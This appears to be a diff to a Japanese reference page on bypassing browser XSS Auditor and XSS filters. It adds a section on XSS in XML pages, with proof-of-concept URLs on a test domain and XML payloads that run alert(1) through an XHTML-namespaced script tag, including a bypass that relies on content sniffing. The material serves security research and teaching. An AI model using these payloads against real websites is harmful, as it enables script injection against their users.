@@ -12,6 +12,7 @@ XSS Auditor、XSSフィルターのバイパスについてまとめたページ
       - [削除される場合](#削除される場合)
       - [置換される場合](#置換される場合)
     - [リクエスト文字列をdocument.write()するもの以外のDOM based XSS](#リクエスト文字列をdocumentwriteするもの以外のdom-based-xss)
+    - [XMLページでのXSS](#xmlページでのxss)
     - [http(s):リンクの作成](#httpsリンクの作成)
     - [外部にリクエストを送信できるタグ](#外部にリクエストを送信できるタグ)
     - [任意のCSSの記述](#任意のcssの記述)
@@ -115,6 +116,18 @@ https://vulnerabledoma.in/bypass/dom_redirect#javascript:alert(1)
 <script>
 location.href=decodeURIComponent(location.hash.slice(1));
 </script>
+```
+### XMLページでのXSS
+https://vulnerabledoma.in/bypass/xml?q=%3Cscript%20xmlns=%22http://www.w3.org/1999/xhtml%22%3Ealert(1)%3C/script%3E
+```xml
+<?xml version="1.0"?><html><script xmlns="http://www.w3.org/1999/xhtml">alert(1)</script></html>
+```
+
+なお、ページの先頭から文字列を記述でき、`Content-Type`が正しく指定されておらず、Content SniffingによりXMLが選択された場合にもバイパスが起こる。
+
+https://vulnerabledoma.in/bypass/text?mime=unknown&q=%3C?xml%20version=%221.0%22?%3E%3Cscript%20xmlns=%22http://www.w3.org/1999/xhtml%22%3Ealert(1)%3C/script%3E
+```xml
+<?xml version="1.0"?><script xmlns="http://www.w3.org/1999/xhtml">alert(1)</script>
 ```
 
 これ以下はスクリプトの実行には至らないが、記述が許容されており、ある程度攻撃に利用できる可能性を持つもの。
@@ -747,7 +760,7 @@ trailer
 PoC:
 
 https://vulnerabledoma.in/bypass/text?q=%3C?xml%20version=%221.0%22?%3E%3Cx:script%20xmlns:x=%22http://www.w3.org/1999/xhtml%22%3Ealert%281%26%23x29%3B%3C/x:script%3E
-```
+```xml
 <?xml version="1.0"?><x:script xmlns:x="http://www.w3.org/1999/xhtml">alert(1&#x29;</x:script>
 ```
 
